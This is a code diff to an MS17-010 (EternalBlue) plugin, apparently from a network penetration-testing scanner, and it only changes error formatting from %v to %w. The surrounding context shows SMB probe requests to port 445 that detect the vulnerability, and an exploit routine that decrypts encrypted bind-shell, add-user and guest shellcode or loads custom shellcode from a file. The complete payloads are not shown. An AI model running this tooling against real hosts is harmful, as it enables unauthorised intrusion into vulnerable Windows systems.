@@ -175,13 +175,13 @@ func (p *MS17010Plugin) Exploit(ctx context.Context, info *common.HostInfo, cred
 func aesDecrypt(crypted string, key string) (string, error) {
 	cryptedBytes, err := base64.StdEncoding.DecodeString(crypted)
 	if err != nil {
-		return "", fmt.Errorf("base64解码失败: %v", err)
+		return "", fmt.Errorf("base64解码失败: %w", err)
 	}
 
 	keyBytes := []byte(key)
 	block, err := aes.NewCipher(keyBytes)
 	if err != nil {
-		return "", fmt.Errorf("创建AES密码块失败: %v", err)
+		return "", fmt.Errorf("创建AES密码块失败: %w", err)
 	}
 
 	if len(cryptedBytes) < aes.BlockSize {
@@ -298,23 +298,23 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 	// 使用统一TCP包装器，支持代理和限流
 	conn, err := common.WrapperTcpWithTimeout("tcp", ip+":445", time.Duration(common.Timeout)*time.Second)
 	if err != nil {
-		return false, "", fmt.Errorf("连接错误: %v", err)
+		return false, "", fmt.Errorf("连接错误: %w", err)
 	}
 	defer conn.Close()
 
 	if err = conn.SetDeadline(time.Now().Add(time.Duration(common.Timeout) * time.Second)); err != nil {
-		return false, "", fmt.Errorf("设置超时错误: %v", err)
+		return false, "", fmt.Errorf("设置超时错误: %w", err)
 	}
 
 	// SMB协议协商
 	if _, err = conn.Write(negotiateProtocolRequest); err != nil {
-		return false, "", fmt.Errorf("发送协议请求错误: %v", err)
+		return false, "", fmt.Errorf("发送协议请求错误: %w", err)
 	}
 
 	reply := make([]byte, 1024)
 	if n, err := conn.Read(reply); err != nil || n < 36 {
 		if err != nil {
-			return false, "", fmt.Errorf("读取协议响应错误: %v", err)
+			return false, "", fmt.Errorf("读取协议响应错误: %w", err)
 		}
 		return false, "", fmt.Errorf("协议响应不完整")
 	}
@@ -325,13 +325,13 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 
 	// 建立会话
 	if _, err = conn.Write(sessionSetupRequest); err != nil {
-		return false, "", fmt.Errorf("发送会话请求错误: %v", err)
+		return false, "", fmt.Errorf("发送会话请求错误: %w", err)
 	}
 
 	n, err := conn.Read(reply)
 	if err != nil || n < 36 {
 		if err != nil {
-			return false, "", fmt.Errorf("读取会话响应错误: %v", err)
+			return false, "", fmt.Errorf("读取会话响应错误: %w", err)
 		}
 		return false, "", fmt.Errorf("会话响应不完整")
 	}
@@ -362,12 +362,12 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 	treeConnectRequest[33] = userID[1]
 
 	if _, err = conn.Write(treeConnectRequest); err != nil {
-		return false, osVersion, fmt.Errorf("发送树连接请求错误: %v", err)
+		return false, osVersion, fmt.Errorf("发送树连接请求错误: %w", err)
 	}
 
 	if n, err := conn.Read(reply); err != nil || n < 36 {
 		if err != nil {
-			return false, osVersion, fmt.Errorf("读取树连接响应错误: %v", err)
+			return false, osVersion, fmt.Errorf("读取树连接响应错误: %w", err)
 		}
 		return false, osVersion, fmt.Errorf("树连接响应不完整")
 	}
@@ -380,12 +380,12 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 	transNamedPipeRequest[33] = userID[1]
 
 	if _, err = conn.Write(transNamedPipeRequest); err != nil {
-		return false, osVersion, fmt.Errorf("发送管道请求错误: %v", err)
+		return false, osVersion, fmt.Errorf("发送管道请求错误: %w", err)
 	}
 
 	if n, err := conn.Read(reply); err != nil || n < 36 {
 		if err != nil {
-			return false, osVersion, fmt.Errorf("读取管道响应错误: %v", err)
+			return false, osVersion, fmt.Errorf("读取管道响应错误: %w", err)
 		}
 		return false, osVersion, fmt.Errorf("管道响应不完整")
 	}
@@ -431,7 +431,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 		var err error
 		sc, err = aesDecrypt(scEnc, defaultKey)
 		if err != nil {
-			return fmt.Errorf("解密bind shellcode失败: %v", err)
+			return fmt.Errorf("解密bind shellcode失败: %w", err)
 		}
 
 	case "add":
@@ -440,7 +440,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 		var err error
 		sc, err = aesDecrypt(scEnc, defaultKey)
 		if err != nil {
-			return fmt.Errorf("解密add shellcode失败: %v", err)
+			return fmt.Errorf("解密add shellcode失败: %w", err)
 		}
 
 	case "guest":
@@ -449,7 +449,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 		var err error
 		sc, err = aesDecrypt(scEnc, defaultKey)
 		if err != nil {
-			return fmt.Errorf("解密guest shellcode失败: %v", err)
+			return fmt.Errorf("解密guest shellcode失败: %w", err)
 		}
 
 	default:
@@ -457,7 +457,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 		if strings.Contains(common.Shellcode, "file:") {
 			read, err := ioutil.ReadFile(common.Shellcode[5:])
 			if err != nil {
-				return fmt.Errorf("读取Shellcode文件失败: %v", err)
+				return fmt.Errorf("读取Shellcode文件失败: %w", err)
 			}
 			sc = fmt.Sprintf("%x", read)
 		} else {
@@ -473,7 +473,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 	// 解码shellcode
 	scBytes, err := hex.DecodeString(sc)
 	if err != nil {
-		return fmt.Errorf("Shellcode解码失败: %v", err)
+		return fmt.Errorf("Shellcode解码失败: %w", err)
 	}
 
 	// 这里应该执行完整的EternalBlue利用逻辑
